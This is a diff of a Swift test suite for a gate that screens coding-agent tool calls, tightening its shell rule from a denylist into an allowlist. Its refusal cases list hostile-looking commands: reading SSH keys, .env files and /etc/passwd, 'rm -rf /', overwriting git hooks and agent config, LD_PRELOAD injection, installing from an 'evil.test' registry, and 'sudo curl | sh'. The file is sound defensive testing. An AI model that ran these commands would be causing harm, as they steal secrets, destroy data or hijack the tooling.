@@ -228,6 +228,66 @@ struct ApprovalGateTests {
         }
     }
 
+    @Test("a Grep glob with ? or a character class is refused, so it cannot spell a protected name", arguments: [
+        ".e?v", "**/.en[v]", ".gi[t]/config", "**/.ss?/*", "*.?em", "[.]env", ".env?", "*.sw[i]ft", "a?", "[a-z]*",
+        "**/.[g]it/**", "id_rs?", "CLAUDE.m?", ".clau[d]e/*", "*.p[e]m",
+    ])
+    func grepGlobWildcards(_ glob: String) {
+        #expect(evaluate(request("Grep", ["pattern": "x", "glob": glob])) == .no(.protectedPath), "\(glob)")
+    }
+
+    @Test("the phone is shown the Grep's glob, type and path")
+    func grepShowsEverything() {
+        let result = evaluate(request("Grep", ["pattern": "TODO", "path": "src", "glob": "*.swift", "type": "swift"]))
+        #expect(result == .eligible(.read, "Grep TODO\nin /Users/tester/work/proj/src\nglob: *.swift\ntype: swift"))
+        #expect(evaluate(request("Grep", ["pattern": "TODO"])) == .eligible(.read, "Grep TODO\nin /Users/tester/work/proj"))
+        #expect(evaluate(request("Grep", ["pattern": "x", "type": "swift"]))
+                == .eligible(.read, "Grep x\nin /Users/tester/work/proj\ntype: swift"))
+    }
+
+    @Test("a Grep type, or a Grep or Glob path, that is not a string is malformed")
+    func readFieldTypes() {
+        #expect(evaluate(request("Grep", ["pattern": "x", "type": 5])) == .no(.malformed))
+        #expect(evaluate(request("Grep", ["pattern": "x", "path": 5])) == .no(.malformed))
+        #expect(evaluate(request("Grep", ["pattern": "x", "path": ["src"]])) == .no(.malformed))
+        #expect(evaluate(request("Glob", ["pattern": "*.swift", "path": 5])) == .no(.malformed))
+    }
+
+    @Test("apply_patch may name its working directory, but only the session's own", arguments: [
+        ("workdir", "/Users/tester/work/proj"), ("workdir", "."), ("workdir", "src/.."), ("cwd", "/Users/tester/work/proj"),
+        ("cwd", "./"), ("workdir", "/Users/tester/work/proj/"), ("workdir", "~/work/proj"),
+    ])
+    func patchWorkdirSame(_ field: String, _ dir: String) {
+        let patch = "*** Begin Patch\n*** Update File: src/a.swift\n*** End Patch"
+        let result = evaluate(request("apply_patch", ["command": patch, field: dir], agent: "codex"))
+        guard case .eligible(.edit, _) = result else { Issue.record("\(field)=\(dir): \(result)"); return }
+    }
+
+    @Test("apply_patch with a different working directory is refused", arguments: [
+        ("workdir", "/tmp"), ("workdir", "/"), ("workdir", ".."), ("workdir", "src"), ("workdir", "/Users/tester"),
+        ("workdir", "/Users/tester/work/other"), ("cwd", "/tmp"), ("cwd", "sub"), ("workdir", "~"),
+        ("workdir", "/Users/tester/work/proj/.."),
+    ])
+    func patchWorkdirDifferent(_ field: String, _ dir: String) {
+        let patch = "*** Begin Patch\n*** Update File: src/a.swift\n*** End Patch"
+        #expect(evaluate(request("apply_patch", ["command": patch, field: dir], agent: "codex")) == .no(.outsideProject),
+                "\(field)=\(dir)")
+    }
+
+    @Test("apply_patch workdir that is not a string, or is empty, is malformed; one that is a link to the project is fine")
+    func patchWorkdirShapes() {
+        let patch = "*** Begin Patch\n*** Update File: src/a.swift\n*** End Patch"
+        for bad: Any in [5, "", ["a"], NSNull()] {
+            #expect(evaluate(request("apply_patch", ["command": patch, "workdir": bad], agent: "codex")) == .no(.malformed))
+        }
+        let linked = evaluate(request("apply_patch", ["command": patch, "workdir": "/tmp/link"], agent: "codex"),
+                              links: ["/tmp/link": project])
+        guard case .eligible(.edit, _) = linked else { Issue.record("got \(linked)"); return }
+        // The same patch, with the link going somewhere else, is refused.
+        #expect(evaluate(request("apply_patch", ["command": patch, "workdir": "/tmp/link"], agent: "codex"),
+                         links: ["/tmp/link": "/elsewhere"]) == .no(.outsideProject))
+    }
+
     @Test("a Grep glob that is not a string is malformed")
     func grepGlobType() {
         #expect(evaluate(request("Grep", ["pattern": "x", "glob": 5])) == .no(.malformed))
@@ -580,15 +640,23 @@ struct ApprovalPathTests {
     }
 }
 
-// MARK: - Shell denylist (rule 7)
+// MARK: - Shell allowlist (rule 7)
 
-struct ShellDenylistTests {
-    @Test("a benign command is eligible and shown whole", arguments: [
-        "swift build", "swift test --filter Foo", "ls -la src", "git status", "git diff HEAD~1",
-        "rm -rf .build", "rm build/*.o", "echo hi > out.txt", "echo hi >> logs/out.txt",
-        "swift build 2>&1 | tail -20", "make > /dev/null 2>&1", "chmod +x scripts/test.sh",
-        "chmod -R u+w .", "FOO=1 swift build", "npm run lint && npm test", "cat Package.swift | head",
-        "grep -rn sync Sources", "mkdir -p build/out",
+struct ShellAllowlistTests {
+    @Test("a command made of understood parts is eligible and shown whole", arguments: [
+        "swift build", "swift test --filter Foo", "swift build -c release", "ls -la src", "git status", "git diff HEAD~1",
+        "git add Sources/x.swift", "git commit -m wip", "git log --oneline -5", "git show HEAD --stat", "git branch",
+        "git switch main", "git checkout -b feature", "git stash", "git restore README.md", "git fetch origin",
+        "git pull origin main", "git --no-pager log", "rm -rf .build", "rm build/*.o", "echo hi > out.txt",
+        "echo hi >> logs/out.txt", "swift build 2>&1 | tail -20", "make > /dev/null 2>&1", "npm run lint && npm test",
+        "cat Package.swift | head", "grep -rn sync Sources", "mkdir -p build/out", "CI=1 swift build",
+        "NODE_ENV=test npm test", "rg foo Sources", "cat README.md", "make", "make test", "make -j4 all", "npm test",
+        "npm run build", "npm ci", "npm install lodash", "yarn", "yarn test", "pnpm lint", "cargo build", "cargo test",
+        "cargo fmt -- --check", "cargo clippy", "cargo check", "go build ./...", "go test ./...", "go vet ./...", "pytest",
+        "pytest tests/ -x", "python3 -m pytest", "python3 -m unittest discover tests", "wc -l Sources/x.swift",
+        "head -n 20 README.md", "stat README.md", "file Package.swift", "diff a.txt b.txt", "echo hi",
+        "pwd", "which swift", "true", "find . -name *.swift", "find Sources -type f", "touch a.txt", "cp a.txt b.txt",
+        "mv a.txt b.txt", "ls; pwd", "true && ls", "ls || echo none",
     ])
     func eligible(_ command: String) {
         #expect(bash(command) == .eligible(.shell, command), "\(command)")
@@ -625,9 +693,9 @@ struct ShellDenylistTests {
         #expect(bash(command) == .no(.denylist), "\(command)")
     }
 
-    @Test("a chmod inside the project is fine, the same chmod outside is not")
+    @Test("chmod is not on the list, inside the project or out")
     func chmodBoth() {
-        #expect(isEligible(bash("chmod 755 scripts/run.sh")))
+        #expect(bash("chmod 755 scripts/run.sh") == .no(.denylist))
         #expect(bash("chmod 755 /usr/bin/run") == .no(.denylist))
     }
 
@@ -646,18 +714,151 @@ struct ShellDenylistTests {
         #expect(isEligible(bash(command)), "\(command)")
     }
 
-    @Test("write and move commands stay eligible inside the project", arguments: [
+    @Test("file commands and redirects inside the project stay eligible", arguments: [
         "mv a.txt b.txt", "mv build/a build/b", "cp -r src backup", "cp a.txt ./b.txt", "cp -t out a.txt",
-        "cp --target-directory=out a.txt", "ln -s a.txt link", "ln -sf ../proj/a.txt link",
-        "echo x | tee out.txt", "echo x | tee -a logs/out.txt", "echo x | tee", "install -m 755 a.sh bin/a.sh",
-        "install -d build/out", "rsync -a src/ backup/", "rsync -a --exclude=*.o src/ backup/",
-        "dd if=/dev/zero of=build/blob bs=1k count=1", "dd of=out.bin", "dd if=/etc/hosts of=out.txt",
-        "find . -name *.o -delete", "find src -type f -delete", "find . -fprint found.txt", "find / -name x",
-        "find /tmp -name x", "mkdir out && cp a out", "echo x >| out.txt", "echo x >& out.txt",
-        "make 2>&1", "make >&2", "echo x >&-",
+        "cp --target-directory=out a.txt", "mkdir out && cp a out", "echo x >| out.txt", "echo x >& out.txt",
+        "make 2>&1", "make >&2", "echo x >&-", "touch a.txt", "rm -rf build", "cat < in.txt", "echo a > a.txt 2> err.txt",
+        "ls > /dev/null", "ls 2> /dev/null", "echo hi > /dev/stderr",
     ])
     func writesInside(_ command: String) {
         #expect(bash(command) == .eligible(.shell, command), "\(command)")
+    }
+
+    @Test("writers that are not on the list are refused even inside the project", arguments: [
+        "ln -s a.txt link", "ln -sf a link", "echo x | tee out.txt", "echo x | tee", "echo x | tee -a logs/out.txt",
+        "install -m 755 a.sh bin/a.sh", "install -d build/out", "rsync -a src/ backup/", "rsync -a --exclude=*.o src/ backup/",
+        "dd of=out.bin", "dd if=/dev/zero of=build/blob bs=1k count=1", "sort -o out.txt in.txt", "sort in.txt",
+        "uniq in.txt out.txt", "tar -cf out.tar src", "tar -C build -xf a.tar", "unzip -d out a.zip", "unzip a.zip",
+        "chmod +x run.sh", "chown me a", "touch2 a", "sed -i s/a/b/ src/x.swift", "awk 1 file", "xxd a b",
+        "curl -o out.txt x", "zip out.zip a", "gzip a", "patch -p1", "truncate -s 0 a",
+    ])
+    func unlistedWriters(_ command: String) {
+        #expect(bash(command) == .no(.denylist), "\(command)")
+    }
+
+    @Test("find with an action is refused, a plain find is not", arguments: [
+        "find . -delete", "find . -name *.o -delete", "find src -type f -delete", "find . -fprint found.txt",
+        "find . -fprint0 found.txt", "find . -fprintf out %p", "find . -fls out", "find . -exec rm x", "find . -execdir ls",
+        "find . -ok rm x", "find . -okdir rm x", "find . -name x -exec grep y +", "find . -print -delete",
+    ])
+    func findActions(_ command: String) {
+        #expect(bash(command) == .no(.denylist), "\(command)")
+    }
+
+    @Test("a path outside the project is refused for every listed program", arguments: [
+        "find /tmp -name x", "find / -name x", "find .. -name x", "ls /", "ls ..", "ls ~", "ls /etc", "cat /etc/hosts",
+        "cat ../x", "head /etc/passwd", "grep -r x /usr", "rg x ../other", "wc -l ~/x", "stat /", "file /bin/ls", "diff a /tmp/b",
+        "git add /etc/hosts", "git add ../x", "git diff /tmp/a /tmp/b", "git checkout -- ../x", "git restore /etc/hosts",
+        "cp /etc/hosts .", "cp a /tmp/a", "mv a /tmp/a", "mv /etc/x .", "rm /etc/hosts", "rm -rf ..", "rm -rf /",
+        "rm -rf ~/stuff", "mkdir /tmp/x", "touch /tmp/x", "echo x > /tmp/x", "echo x >> ../x", "cat < /etc/hosts",
+        "swift build --build-path /tmp/b", "swift build --scratch-path=/tmp/b", "cargo build --target-dir /tmp/t",
+        "cargo build --target-dir=/tmp/t", "go test -modfile=/tmp/go.mod ./...", "make CC=/tmp/cc", "make SHELL=/bin/sh",
+        "pytest /tmp/tests", "pytest --rootdir=/tmp", "pytest -c /tmp/pytest.ini", "npm run build -- --out=/tmp/x",
+        "grep -r x --include=/tmp/y .", "ls -I/tmp", "git log --output=/tmp/x", "git diff --output /tmp/x",
+    ])
+    func outsideTheProject(_ command: String) {
+        #expect(bash(command) == .no(.denylist), "\(command)")
+    }
+
+    @Test("a protected path is refused for reads, writes and redirects", arguments: [
+        // writes the review found
+        "cp x .git/hooks/pre-commit", "cp x .git/config", "echo x > .claude/settings.local.json", "echo x >> .claude/settings.json",
+        "tee CLAUDE.md", "echo x | tee CLAUDE.md", "mv x .envrc", "mv x CLAUDE.md", "mv x AGENTS.md", "cp x .env",
+        "cp x .env.local", "cp x .npmrc", "cp x .netrc", "cp x id_rsa", "cp x key.pem", "cp x server.key",
+        "cp x .github/workflows/ci.yml", "cp x .vscode/settings.json", "cp x .idea/x", "cp x .ssh/authorized_keys",
+        "cp x .aws/credentials", "cp x .gnupg/x", "cp x .codex/config.toml", "cp x node_modules/.bin/tool",
+        "cp x .zshrc", "cp x .bashrc", "cp x .profile", "mv x .git", "rm .git/hooks/pre-commit", "rm -rf .git", "rm CLAUDE.md",
+        "rm -rf .claude", "mkdir .git/hooks", "mkdir .ssh", "touch .envrc", "touch CLAUDE.md", "touch .git/x",
+        "echo x > CLAUDE.md", "echo x > AGENTS.md", "echo x > .env", "echo x > .git/config", "echo x >> .zshrc",
+        "echo x > .github/x", "echo x &> .env", "echo x >| .envrc", "echo x 2> .git/err", "echo x >& .env",
+        "git add .git/config", "git add .env", "git add CLAUDE.md", "git add .claude/settings.json", "git restore .env",
+        "git checkout -- CLAUDE.md", "git checkout .git",
+        // reads of the same
+        "cat .env", "cat .git/config", "cat CLAUDE.md", "head .envrc", "grep x .env", "rg x .git", "ls .git", "ls .ssh",
+        "cat id_rsa", "cat server.pem", "stat .env", "diff .env x", "cat < .env", "cat < .git/config",
+        "cat .git/../.git/config", "cat ./.env", "cat sub/../.env",
+    ])
+    func protectedPaths(_ command: String) {
+        #expect(bash(command) == .no(.denylist), "\(command)")
+    }
+
+    @Test("slashes, dots and tildes do not make an outside path look inside", arguments: [
+        "cat //etc/hosts", "cat /./etc/hosts", "cat /etc//hosts", "cat ///etc/hosts", "cp x //tmp/x", "cp x /./tmp/x",
+        "cp x ./../x", "cp x ./sub/../../x", "cat ./../x", "cat .//..//x", "cp x ~/x", "cp x ~", "cp x ~root/x",
+        "cat ~/.ssh/id_rsa", "ls ~/Library", "cat ~/Library/Keychains/x", "ls ~/library/Preferences", "cat ~/.claude/x",
+        "cat ~/.codex/x", "echo x > //tmp/x", "echo x > ./../x", "echo x > ~/x", "cat a >~/x", "echo x>/tmp/x",
+        "cat /Users/tester/.ssh/known_hosts", "cat /Users/tester/Library/x", "cat /Users/tester/.zshrc", "ls /Users/tester",
+        "cat /Users/tester/work/other/x", "cat /Users/tester/work/proj/../other/x", "cat /Users/tester/work/proj/../../x",
+    ])
+    func slashTricks(_ command: String) {
+        #expect(bash(command) == .no(.denylist), "\(command)")
+    }
+
+    @Test("an environment prefix may not change what runs or where it looks", arguments: [
+        "PATH=/tmp swift build", "PATH=. make", "PATH=/tmp:/usr/bin ls", "DYLD_INSERT_LIBRARIES=/tmp/x.dylib ls",
+        "DYLD_LIBRARY_PATH=/tmp ls", "LD_PRELOAD=/tmp/x.so ls", "LD_LIBRARY_PATH=/tmp ls", "NODE_OPTIONS=--require=/tmp/x npm test",
+        "NODE_OPTIONS=x npm test", "PYTHONPATH=/tmp pytest", "PYTHONSTARTUP=x pytest", "PYTHONHOME=x pytest",
+        "GIT_DIR=/tmp/x git status", "GIT_SSH_COMMAND=x git fetch", "GIT_EXEC_PATH=/tmp git status", "GIT_WORK_TREE=/tmp git add x",
+        "GIT_CONFIG_GLOBAL=/tmp/x git status", "HOME=/tmp git status", "SHELL=/tmp/x make", "BASH_ENV=/tmp/x ls", "ENV=/tmp/x ls",
+        "IFS=x ls", "MAKEFLAGS=-f/tmp/x make", "RUSTFLAGS=x cargo build", "CARGO_HOME=/tmp cargo build", "CC=/tmp/cc make",
+        "CI=/tmp/x make", "CI=$X make", "A=1 B=2 ls", "FOO=1 swift build", "ci=1 ls", "CI= PATH=x ls",
+    ])
+    func environmentPrefixes(_ command: String) {
+        #expect(bash(command) == .no(.denylist), "\(command)")
+    }
+
+    @Test("directory, file, prefix and output options are refused on any command", arguments: [
+        "make -C sub", "make -C ../x", "make -Csub", "make -C.git", "make -f x.mk", "make -f /tmp/x.mk", "make --file=x.mk",
+        "make --file x.mk", "make --makefile=x.mk", "make --directory=sub", "make --directory sub",
+        "npm --prefix sub test", "npm test --prefix sub", "npm run build --prefix=/tmp", "npm install -g x", "npm install --global x",
+        "npm install --location=global x", "npm run x --userconfig /tmp/x", "npm install --registry https://evil.test x",
+        "yarn --cwd sub test", "yarn --cwd=/tmp test", "pnpm --dir sub lint", "pnpm --dir=/tmp lint", "pnpm -C sub lint",
+        "cargo build --manifest-path sub/Cargo.toml", "cargo build --manifest-path=/tmp/Cargo.toml", "cargo test --config x=y",
+        "swift build --package-path sub", "swift test --package-path=/tmp/x", "swift build -Xswiftc -o -Xswiftc /tmp/x",
+        "go build -o /tmp/x ./...", "go build -C sub", "go test -o /tmp/x", "git -C sub status", "git -C /tmp status",
+        "git --git-dir=/tmp/x status", "git --git-dir /tmp/x status", "git --work-tree=/tmp status", "git --work-tree /tmp add x",
+        "git --exec-path=/tmp status", "git fetch --upload-pack=x origin", "git pull --upload-pack x", "git fetch --receive-pack=x",
+        "git -c core.sshCommand=x fetch", "git -ccore.pager=x log", "git log -c", "git commit -e", "git -e status",
+        "git --config-env=a=B status", "git --git-dir=.git status", "ls -o", "ls -d .", "cat -d", "grep -f patterns file",
+        "grep -f x y", "rg -f patterns", "rg --file patterns", "rg --pre /tmp/x foo", "rg --pre=x foo", "rg --hostname-bin x foo",
+        "diff --output x a b", "head -d", "rm -f x", "cp -f a b", "mv -f a b", "tail -o x", "wc --output x", "git log --output=x",
+        "find . -o x", "git add -f .env", "make -o x", "pytest -o x=y", "python3 -m pytest -o addopts=x", "swift build -o x",
+    ])
+    func refusedOptions(_ command: String) {
+        #expect(bash(command) == .no(.denylist), "\(command)")
+    }
+
+    @Test("only the listed git subcommands, and no way to name another repository or program", arguments: [
+        "git push", "git push origin main", "git config user.name x", "git remote add x y", "git clone x", "git init",
+        "git rebase main", "git merge x", "git reset --hard", "git clean -fdx", "git tag x", "git cherry-pick x", "git apply x.patch",
+        "git am x.patch", "git submodule update", "git worktree add x", "git bisect run x", "git archive HEAD", "git gc",
+        "git filter-branch", "git ls-remote origin", "git mv a b", "git rm x", "git revert x", "git hook run x", "git daemon",
+        "git", "git --version", "git -P", "git --no-pager", "git --paginate log", "git --no-pager -p log", "git foo",
+        "git fetch host:repo", "git fetch git@host:repo", "git fetch https://host/repo", "git fetch origin +a:b", "git pull user@host:x",
+        "git fetch /tmp/repo", "git fetch ../repo", "git pull ../repo main", "git fetch origin refs/heads/*:refs/heads/*",
+    ])
+    func gitIsNarrow(_ command: String) {
+        #expect(bash(command) == .no(.denylist), "\(command)")
+    }
+
+    @Test("runners accept only their listed subcommands, first", arguments: [
+        "swift run", "swift package update", "swift", "swift --version", "swift -c release build", "npm exec x", "npm publish",
+        "npm i", "npm", "npm x", "npm --foo run x", "npm pack", "yarn dlx x", "yarn exec x", "yarn node x", "yarn --foo test",
+        "pnpm dlx x", "pnpm exec x", "pnpm publish", "cargo run", "cargo install x", "cargo publish", "cargo", "cargo --version",
+        "go run x.go", "go get x", "go install x", "go generate", "go", "python3", "python3 -c x", "python3 x.py", "python3 -m pip install x",
+        "python3 -m venv x", "python3 -m http.server", "python3 -m", "python3 -m pytest2", "python3 -u -m pytest", "pypy3 -m pytest",
+        "make; sh x", "pytest; ./x",
+    ])
+    func runnersAreNarrow(_ command: String) {
+        #expect(bash(command) == .no(.denylist), "\(command)")
+    }
+
+    @Test("a URL, a remote or a command word is not a path", arguments: [
+        "git fetch https://host/x", "npm install https://host/x.tgz", "npm install git+ssh://host/x", "cat file://x",
+        "make URL=https://x", "echo x > http://x", "swift build --foo=https://x",
+    ])
+    func urls(_ command: String) {
+        #expect(bash(command) == .no(.denylist), "\(command)")
     }
 
     @Test("mv, cp, ln, tee, install, rsync, dd, find and redirects that leave the project are refused", arguments: [
@@ -716,14 +917,28 @@ struct ShellDenylistTests {
         #expect(bash(command) == .no(.denylist), "\(command)")
     }
 
-    @Test("plain git, a bare env or time, and look-alikes stay eligible", arguments: [
-        "git status", "git diff HEAD~1", "git -C sub status", "git --no-pager log", "git commit -c HEAD",
-        "git log --exec-path-ish", "env", "env -i", "env FOO=1", "env A=1 B=2", "time", "rsync -a --exclude=x src/ dst/",
-        "rsync -a --delete src/ dst/", "rsync -avz src/ dst/", "bash --version",
-        "zsh --no-rcs", "bash", "sh", "source", ".", "echo xargs", "echo exec", "ls nohup.out", "cat time.txt", "swift test --filter time",
+    @Test("look-alike words and arguments that merely mention a refused program are fine", arguments: [
+        "git status", "git diff HEAD~1", "git --no-pager log", "git log --exec-path-ish", "echo xargs", "echo exec",
+        "ls nohup.out", "cat time.txt", "swift test --filter time", "make sync", "echo env", "echo rsync -e", "cat env.txt",
+        "git log --oneline --since=2.days", "git diff main..feature", "git log --format=%h", "git show HEAD~2:README.md",
+        "echo a=b", "echo --prefixed", "ls --color=always", "ls -la", "grep -rn --include=*.swift foo .", "rg -n -i foo Sources",
+        "rg -t swift foo", "head -n 5 -q a b", "echo hello world",
     ])
     func notRunners(_ command: String) {
         #expect(isEligible(bash(command)), "\(command)")
+    }
+
+    @Test("programs by absolute path, shells, env, time and every other unlisted name are refused", arguments: [
+        "/usr/bin/swift build", "/bin/ls -la", "/usr/bin/git status", "/opt/homebrew/bin/node --version", "~/.cargo/bin/cargo build",
+        "/bin/echo hi", "bash", "sh", "bash --version", "zsh --no-rcs", "zsh --version", "source", ".", "env", "env -i", "env FOO=1", "env A=1 B=2",
+        "time", "gradle test", "xcodebuild test", "brew install x", "pip install x", "pip3 install x", "gem install x", "open .",
+        "say hi", "kill 1", "ps", "top", "date", "whoami", "id", "uname -a", "printenv", "export X=1", "alias x=y", "set", "unset X",
+        "test -f x", "[ -f x ]", "read x", "wait", "sleep 1", "jobs", "nice ls", "timeout 5 ls", "watch ls", "xargs ls", "tee x",
+        "less README.md", "vim x", "nano x", "emacs x", "code .", "osascript x", "defaults read x", "security x", "launchctl list",
+        "sudo ls", "doas ls", "su", "crontab -l", "curl x", "wget x", "nc x", "ssh x", "scp a b", "ftp x", "telnet x", "eval ls",
+    ])
+    func unlistedPrograms(_ command: String) {
+        #expect(bash(command) == .no(.denylist), "\(command)")
     }
 
     @Test("syntax that hides what runs is refused outright", arguments: [
@@ -770,11 +985,18 @@ struct ShellDenylistTests {
         #expect(bash(command) == .no(.denylist), "\(command)")
     }
 
-    @Test("an interpreter running a file, and look-alike names, stay eligible", arguments: [
+    @Test("an interpreter with no script is not on the list either", arguments: [
         "python3 -V", "python3 --version", "node -v", "node --version", "perl -v", "ruby -v", "php -v", "lua -v",
-        "bun --version", "deno --version", "ls cdrom", "echo cdx", "cat script.cd", "ls pythonic", "cat perl.txt", "ls awkward", "swift build -c release",
+        "bun --version", "deno --version", "python3 -m pytest2", "node", "python", "perl", "ruby",
     ])
-    func runningAFile(_ command: String) {
+    func interpreterAlone(_ command: String) {
+        #expect(bash(command) == .no(.denylist), "\(command)")
+    }
+
+    @Test("look-alike names are fine", arguments: [
+        "ls cdrom", "echo cdx", "cat script.cd", "ls pythonic", "cat perl.txt", "ls awkward", "swift build -c release",
+    ])
+    func lookAlikes(_ command: String) {
         #expect(isEligible(bash(command)), "\(command)")
     }
 
@@ -791,11 +1013,9 @@ struct ShellDenylistTests {
         #expect(bash(command) == .no(.denylist), "\(command)")
     }
 
-    @Test("a program at an absolute path outside the project, a bare shell and task runners stay eligible", arguments: [
-        "/usr/bin/swift build", "/bin/ls -la", "/usr/bin/git status", "/opt/homebrew/bin/node --version", "~/.cargo/bin/cargo build",
-        "bash", "sh", "bash --version", "zsh --version", "source", ".", "swift build", "swift test --filter Foo",
-        "make", "make test", "make -j4 all", "npm test", "npm run build", "npm run lint -- --fix", "yarn test", "yarn build",
-        "pnpm lint", "pnpm run build", "cargo build", "cargo test", "gradle test", "xcodebuild test",
+    @Test("task runners stay eligible", arguments: [
+        "swift build", "swift test --filter Foo", "make", "make test", "make -j4 all", "npm test", "npm run build",
+        "npm run lint -- --fix", "yarn test", "yarn build", "pnpm lint", "pnpm run build", "cargo build", "cargo test",
         "git status && make test", "ls -la scripts", "cat scripts/test.sh",
     ])
     func taskRunners(_ command: String) {
@@ -824,17 +1044,12 @@ struct ShellDenylistTests {
         #expect(bash(command) == .no(.denylist), "\(command)")
     }
 
-    @Test("ordinary sed, and in-place sed inside the project, stay eligible", arguments: [
-        "sed -n 1,5p README.md", "sed s/a/b/ file", "sed s/a/b/g file", "sed s/a/b/gI file", "sed -n /foo/p file",
-        "sed -e s/a/b/ -e s/c/d/ file", "sed -E s/a+/b/g file", "sed --expression=s/a/b/ file", "sed -n -e 1p file",
-        "sed -ne 1p file", "sed -n 1p error.log", "sed s/a/b/ warnings.txt", "sed --version", "sed 1d file",
-        "sed 2,4d file", "sed /x/d file",
-        "sed -i s/a/b/ src/x.swift", "sed -i.bak s/a/b/ src/x.swift", "sed -i -e s/a/b/ src/x.swift a.txt",
-        "sed --in-place=.bak s/a/b/ src/x.swift", "sed -ni 1p src/x.swift", "sed -i -- s/a/b/ src/x.swift",
-        "sed -n 1p /etc/hosts", "sed s/a/b/ ../x", "cat x | sed s/a/b/",
+    @Test("sed is not on the list, with or without an in-place edit", arguments: [
+        "sed -n 1,5p README.md", "sed s/a/b/ file", "sed -i s/a/b/ src/x.swift", "sed --version", "cat x | sed s/a/b/",
+        "gsed s/a/b/ file", "/usr/bin/sed s/a/b/ file",
     ])
-    func ordinarySed(_ command: String) {
-        #expect(isEligible(bash(command)), "\(command)")
+    func sedIsNotListed(_ command: String) {
+        #expect(bash(command) == .no(.denylist), "\(command)")
     }
 
     @Test("an interpreter given a script file is refused", arguments: [
@@ -855,19 +1070,17 @@ struct ShellDenylistTests {
         #expect(bash(command) == .no(.denylist), "\(command)")
     }
 
-    @Test("python -m pytest, unittest, pip and venv stay eligible", arguments: [
+    @Test("python -m pytest and unittest stay eligible", arguments: [
         "python3 -m pytest", "python3 -m pytest tests/ -x", "python3 -m pytest -k name --maxfail=1", "python -m unittest",
-        "python3 -m unittest discover -s tests", "python3 -m pip install -r requirements.txt", "python3 -m pip list",
-        "python3 -m venv .venv", "python3.12 -m pytest", "python3 -mpytest", "python3 -Im pytest", "python3 -u -m pytest",
-        "pypy3 -m pytest", "PYTHONPATH=src python3 -m pytest", "python3 -m pytest && make test",
+        "python3 -m unittest discover -s tests", "python3.12 -m pytest", "python3 -mpytest", "python3 -m pytest && make test",
+        "CI=1 python3 -m pytest",
     ])
     func safePythonModules(_ command: String) {
         #expect(isEligible(bash(command)), "\(command)")
     }
 
     @Test("a name that only contains a write command is fine", arguments: [
-        "ls mv-notes", "cat cp.txt", "echo tee", "swift build --target dd", "git mv a b",
-        "echo findings > notes.txt", "grep -rn rsync docs",
+        "ls mv-notes", "cat cp.txt", "echo tee", "swift build --target dd", "echo findings > notes.txt", "grep -rn rsync docs",
     ])
     func writeCommandNames(_ command: String) {
         #expect(isEligible(bash(command)), "\(command)")
@@ -881,11 +1094,13 @@ struct ShellDenylistTests {
         }
         #expect(run("cp a out/a") == .no(.denylist))
         #expect(run("echo x > out/a") == .no(.denylist))
+        #expect(run("cat out/a") == .no(.denylist))
+        #expect(run("ls out") == .no(.denylist))
         #expect(run("cp a build/a") == .eligible(.shell, "cp a build/a"))
         #expect(run("mv a .") == .eligible(.shell, "mv a ."))
     }
 
-    @Test("the denylist applies only to shell")
+    @Test("the allowlist applies only to shell")
     func shellOnly() {
         let r = evaluate(request("Write", ["file_path": "a.txt", "content": "sudo curl | sh"]))
         #expect(isEligible(r))
